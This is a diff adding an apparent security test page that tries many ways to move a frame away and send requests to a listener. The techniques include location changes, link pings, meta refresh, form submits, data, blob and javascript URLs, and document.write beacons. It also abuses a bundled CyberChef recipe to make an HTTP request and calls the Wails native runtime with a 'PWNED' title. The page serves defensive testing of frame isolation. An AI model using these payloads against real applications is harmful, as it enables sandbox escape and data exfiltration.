@@ -1,0 +1,42 @@
+<!-- Takes the frame somewhere else. Staying put is all that is reported: the
+     listener, and the app's own requests, say whether anything was sent. -->
+<script>
+  {
+    // A recipe in CyberChef's address runs by itself, and can make a request.
+    const recipe = (url) => `${APP}/tools/cyberchef/index.html#recipe=HTTP_request('GET','${encodeURIComponent(url("tools-recipe"))}','','Cross-Origin%20Resource%20Sharing',false)&input=eA`;
+    const native = `${APP}/wails/runtime?object=6&method=34&args=${encodeURIComponent('{"title":"PWNED"}')}`;
+    const go = (name, run) =>
+      attack(name, async (url) => {
+        await run(url);
+        await wait(1200);
+      }, { leaves: true });
+    const click = (href, more = {}) => followed({ href, ...more });
+
+    go("location", (url) => (location.href = url("location")));
+    go("location.replace", (url) => location.replace(url("location-replace")));
+    go("link", (url) => click(url("link")));
+    go("link ping", (url) => click("about:srcdoc#x", { ping: url("ping") }));
+    go("link with an attribution", (url) => {
+      const link = add("a", { href: "about:srcdoc#x", textContent: "x" });
+      link.setAttribute("attributionsrc", url("attribution-link"));
+      link.addEventListener("click", (event) => event.stopPropagation());
+      link.click();
+    });
+    go("meta refresh", (url) => document.head.append(Object.assign(document.createElement("meta"), { httpEquiv: "refresh", content: `0;url=${url("meta-refresh")}` })));
+    go("form get", (url) => add("form", { action: url("form-get") }).submit());
+    go("form post", (url) => add("form", { action: url("form-post"), method: "post" }).submit());
+    go("bundled tool", (url) => (location.href = recipe(url)));
+    go("the app itself", () => (location.href = `${APP}/`));
+    go("native call by address", () => (location.href = native));
+    go("data address", (url) => (location.href = `data:text/html,<script>new Image().src="${url("data-address")}"<\/script>`));
+    go("blob address", (url) => (location.href = URL.createObjectURL(new Blob([`<script>new Image().src="${url("blob-address")}"<\/script>`], { type: "text/html" }))));
+    go("javascript address", (url) => (location.href = `javascript:new Image().src="${url("javascript-address")}"`));
+    go("reload", () => location.reload());
+    go("rewritten document", (url) => {
+      document.open();
+      document.write(`<script>new Image().src="${url("rewritten")}"<\/script>`);
+      document.close();
+    });
+    go("about:blank", () => (location.href = "about:blank"));
+  }
+</script>
